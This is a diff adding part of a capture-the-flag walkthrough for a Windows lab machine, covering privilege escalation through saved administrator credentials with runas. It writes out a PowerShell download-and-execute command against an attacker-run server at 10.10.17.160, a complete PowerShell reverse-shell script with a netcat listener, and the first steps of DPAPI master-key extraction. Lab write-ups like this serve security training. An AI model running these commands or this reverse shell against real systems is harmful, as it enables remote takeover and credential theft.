@@ -324,6 +324,91 @@ There is aldo ZKAccess3.5 sofware isntalled over at Public\Desktop
 
 <img width="1912" height="287" alt="image" src="https://github.com/user-attachments/assets/416dc9ab-2c2c-4291-adb7-fadc5cf2d239" />
 
+Basically this is instructing us that there is a command that runs as administrator. Runas functions in a simillar manner as sudo does in linux systems.
+One of the main differences is that this would not be a good test:
+````
+C:\Users\security>runas /user:ACCESS\Administrator /savecred "cmd.exe /c whoami"
+````
+The reason for this is that runas wont execute that at the shame shell we are using as security, but it would open a nwe administrator shell and execute the command, amd we would not see it run. Now this command is interesting because /savecred tells us that we can run as administrator without having to enter administrator credentials.
+Now, we can try to make some tests. First, let's try the whoami, but let's try to execute it and then save it's contents somewhere so htat we can access it. Copy paste the following:
+```` 
+runas /user:ACCESS\Administrator /savecred "cmd.exe /c whoami > C:\test-whoami.txt"
+````
+<img width="1917" height="127" alt="image" src="https://github.com/user-attachments/assets/8dd028e6-d673-4fb5-969f-6c6d733ae0c2" />
+
+Good, now this tells us that we can in fact execute as administrator, because the whoami9 returns as adminitrator.
+Now we let's try to get a shell. To test if this is possible let's try a test IEX.
+
+First make a www directory to serve from:
+````
+mkdir www
+````
+Then open a simple python http server inside www:
+````
+python -m http.server
+````
+
+Then create a test.ps1 file, it's contents should be:
+````
+Write-Output "Read me and succeed!" > C:\test.txt
+````
+Then, go back to telnet, and execute the following:
+````
+runas /user:ACCESS\Administrator /savecred "powershell iex(new-object net.webclient).downloadstring('http://10.10.17.160:8000/test.ps1')"
+````
+Now go check the python server:
+<img width="1917" height="70" alt="image" src="https://github.com/user-attachments/assets/1d46bdd5-7e52-40a0-9ae9-42e92094dbdc" />
+
+Good, our target executed a Get on test.ps1. Now to see if it executed:
+````
+type C:\test.txt
+````
+<img width="1917" height="87" alt="image" src="https://github.com/user-attachments/assets/caafcae8-6368-42a0-a469-44192b1c0a64" />
+
+The machine is finished, now we know that we can execute powershell code. We could actually read root.txt this way, but now let's return a shell:
+Copy and save this in a shell.ps1 file inside your www directory, just be carefull to trade your-ip and your port for you tun0 ip and your por of choice, like 4444:
+````
+$client = New-Object System.Net.Sockets.TCPClient('your-ip',your-port);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
+````
+Then open a new shell tab and start netcat, the value of your port must be the same as the one at shell.ps1:
+````
+nc -lnvp <your-port>
+````
+Make sure the python server is also running at the same directory that shell.ps1 is stored, then copy paste this into the target machine:
+````
+runas /user:ACCESS\Administrator /savecred "powershell iex(new-object net.webclient).downloadstring('http://10.10.17.160:8000/shell.ps1')"
+```` 
+
+See that the get from target happened:
+<img width="1230" height="86" alt="image" src="https://github.com/user-attachments/assets/6e9de5d7-befd-46de-93bf-764c7b32a341" />
+
+And confirm that you got shell at netcat:
+<img width="1911" height="200" alt="image" src="https://github.com/user-attachments/assets/136a23b7-9eae-490d-b6bf-62f084b1ca31" />
+
+Then finally, type the root.txt:
+<img width="1915" height="356" alt="image" src="https://github.com/user-attachments/assets/8cfbe77d-3a6f-448b-b526-2fda0d897304" />
+
+This was the mas obvious way to get root with this machine, but there are other says as well.
+
+DPAPI Exploration:
+The stored passwords are encrypted using the same key, that includes adminstrator credentials. First we must accquired the master key:
+Go to this path as security:
+
+````
+cd C:\users\security\Appdata\roaming\Microsoft\Protect\S-1-5-21-953262931-566350628-63446256-1001
+````
+
+<img width="1305" height="205" alt="image" src="https://github.com/user-attachments/assets/7560caaf-b51d-4d49-9ea9-7a5bbaa2b430" />
+
+Use certutil to encode it:
+````
+certutil -encode 0792c32e-48a5-4fe3-8b43-d93d64590580 output
+````
+<img width="1881" height="282" alt="image" src="https://github.com/user-attachments/assets/465846d8-c839-4ed7-bf22-4daa7e33655e" />
+
+
+
+
 
 
 
